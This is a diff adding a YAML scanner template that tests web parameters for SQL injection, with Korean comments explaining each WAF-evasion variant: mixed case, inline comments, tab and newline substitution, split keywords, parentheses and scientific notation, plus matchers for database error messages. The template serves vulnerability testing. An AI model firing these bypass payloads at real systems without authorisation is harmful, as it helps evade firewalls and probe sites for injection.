@@ -1,0 +1,38 @@
+id: sqli-waf-bypass
+
+info:
+  name: 'SQL Injection — WAF Bypass Techniques'
+  severity: 'high'
+  description: |
+    WAF(웹 방화벽) 우회를 위한 인코딩·주석·대소문자 혼용·공백 대체
+    기법을 이용한 SQLi 탐지. 일반 탐지에서 누락되는 변형 페이로드.
+
+definition:
+  method: ['GET', 'POST']
+  position: ['query', 'body', 'form_field']
+
+payloads:
+  - "1 uNiOn SeLeCt NULL--"                # 대소문자 혼용
+  - "1 /*!UNION*/ /*!SELECT*/ NULL--"       # 인라인 주석
+  - "1/**/UNION/**/SELECT/**/NULL--"        # 주석으로 공백 대체
+  - "1%09UNION%09SELECT%09NULL--"           # 탭 문자 공백 대체
+  - "1%0aUNION%0aSELECT%0aNULL--"          # 개행 공백 대체
+  - "1 UN/**/ION SE/**/LECT NULL--"         # 주석으로 키워드 분리
+  - "1' AND 1=1 UNION SELECT NULL--"
+  - "(1) UNION (SELECT NULL)--"             # 괄호 우회
+  - "1e0 UNION SELECT NULL--"               # 과학 표기법
+
+matchers-condition: or
+
+matchers:
+  - type: word
+    words:
+      - 'you have an error in your sql syntax'
+      - 'warning: mysql'
+      - 'ora-'
+      - 'syntax error'
+
+  - type: regex
+    regex:
+      - '\d+\.\d+\.\d+.*mysql'
+      - 'Microsoft SQL Server \d{4}'
